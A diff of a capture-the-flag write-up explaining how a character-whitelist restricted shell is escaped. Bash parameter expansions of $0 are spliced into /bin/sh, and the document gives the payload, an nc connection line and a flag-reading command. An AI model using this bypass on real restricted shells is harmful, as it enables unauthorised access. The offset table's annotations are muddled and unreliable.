@@ -1,4 +1,4 @@
-# Broken Shell — WRITEUP.md
+# Broken Shell :  WRITEUP.md
 ## Technical Deep-Dive
 
 ### Challenge Details
@@ -27,7 +27,7 @@ The restricted script is `/home/restricted_user/broken_shell.sh`, and `$0` resol
 The filter checks the literal bytes of each command line. It does **not** evaluate parameter expansions, command substitutions, globbing, or indirection before validation. Therefore:
 
 - `${HOME}` is **rejected** because the variable name `HOME` contains letters (H, O, M, E).
-- `${0:0:1}` is **accepted** because its syntax contains only `0`, `:`, `{`, `}`, `$` — all whitelisted — even though it expands to `/` (a non-letter).
+- `${0:0:1}` is **accepted** because its syntax contains only `0`, `:`, `{`, `}`, `$` :  all whitelisted :  even though it expands to `/` (a non-letter).
 
 This asymmetry is the entire exploit: any bash parameter expansion whose *syntactic characters* are whitelisted is usable to produce arbitrary *values*.
 
@@ -59,12 +59,12 @@ From the path `/home/restricted_user/broken_shell.sh`, the following offsets yie
 | Char | Offset | Source |
 |------|--------|--------|
 | `/` | 0 | root slash |
-| `b` | 22 | "bro**k**en" — wait, offset 22 is `b` in "broken" |
+| `b` | 22 | "bro**k**en" :  wait, offset 22 is `b` in "broken" |
 | `i` | 11 | "restr**i**cted" |
-| `n` | 27 | "brok**e n**" — offset 27 is `n` |
+| `n` | 27 | "brok**e n**" :  offset 27 is `n` |
 | `/` | 0 | root slash |
-| `s` | 29 | "she**l l**" — offset 29 is `s` |
-| `h` | 30 | "she**ll**" — offset 30 is `h` |
+| `s` | 29 | "she**l l**" :  offset 29 is `s` |
+| `h` | 30 | "she**ll**" :  offset 30 is `h` |
 
 The concatenated payload:
 
@@ -81,12 +81,12 @@ Expands to `/bin/sh`. When executed, the restricted script runs `/bin/sh` (which
 
 **Connection:** `nc 154.57.164.75 32324`
 
-**Line 1 — spawn unrestricted shell:**
+**Line 1 :  spawn unrestricted shell:**
 ```
 ${0:0:1}${0:22:1}${0:11:1}${0:27:1}${0:0:1}${0:29:1}${0:30:1}
 ```
 
-**Line 2 — read the flag:**
+**Line 2 :  read the flag:**
 ```
 cat /home/restricted_user/this_is_the_flag_gg
 ```
@@ -120,10 +120,10 @@ The sandbox's security model treats a character whitelist as equivalent to a com
 ### Lessons / Generalization
 - Never implement security by filtering raw input for a shell; use `execve` allowlists, `rbash` with restricted `PATH`, or a dedicated sandbox (seccomp, containers, namespaces).
 - If expansion is allowed, validate the *expanded* command, not the raw line.
-- The flag file was world-readable (`-rw-rw-r--`), so any user on the box could read it — least privilege would have prevented this even after the shell escape.
+- The flag file was world-readable (`-rw-rw-r--`), so any user on the box could read it :  least privilege would have prevented this even after the shell escape.
 
 ### Files
-- `RUNBOOK.md` — Operational guide
-- `EXECUTIVE_REPORT.md` — Management summary
-- `POC.md` — Proof of concept / solver
-- `poc.sh` — Automated exploit script (see POC.md)
+- `RUNBOOK.md` :  Operational guide
+- `EXECUTIVE_REPORT.md` :  Management summary
+- `POC.md` :  Proof of concept / solver
+- `poc.sh` :  Automated exploit script (see POC.md)
